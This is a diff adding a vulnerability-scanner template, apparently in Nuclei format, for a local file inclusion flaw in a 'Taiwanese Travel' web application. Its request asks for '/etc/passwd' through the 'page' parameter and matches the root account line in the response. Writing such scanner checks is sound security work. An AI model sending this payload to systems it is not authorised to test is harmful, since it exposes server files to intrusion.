@@ -1,0 +1,28 @@
+id: taiwanese-travel-lfi
+info:
+  name: Taiwanese Travel - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - unauth
+  - taiwanese
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?page=/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:x:0:0:'
+  - type: word
+    part: body
+    condition: or
+    words:
+    - travel
+  - type: status
+    status:
+    - 200
